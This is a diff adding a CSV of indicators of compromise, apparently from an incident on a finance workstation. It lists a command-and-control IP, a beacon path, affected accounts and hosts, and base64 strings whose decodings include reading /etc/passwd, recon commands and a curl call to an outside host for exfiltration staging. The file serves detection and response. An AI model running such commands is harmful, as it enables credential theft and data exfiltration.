@@ -1,0 +1,11 @@
+type,value,context
+IP,203.0.113.88,External destination - C2 endpoint
+URL_PATTERN,/api/v1/status,Beacon endpoint on compromised host
+BASE64_STRING,d2hvYW1p,Decoded: whoami - command execution
+BASE64_STRING,Y2F0IC9ldGMvcGFzc3dk,Decoded: cat /etc/passwd - credential access
+BASE64_STRING,Y3VybCBodHRwOi8vMjAzLjAuMTEzLjg4L3VwbG9hZA==,Decoded: curl http://203.0.113.88/upload - exfil staging
+BASE64_STRING,aXBjb25maWcgL2FsbA==,Decoded: ipconfig /all - network recon
+USER,m.rehman,Compromised account on FIN-WS-047
+HOST,FIN-WS-047,Compromised workstation
+IP,10.10.4.47,Source host IP (internal)
+IP,10.10.4.99,RDP source (suspicious - not in normal range)
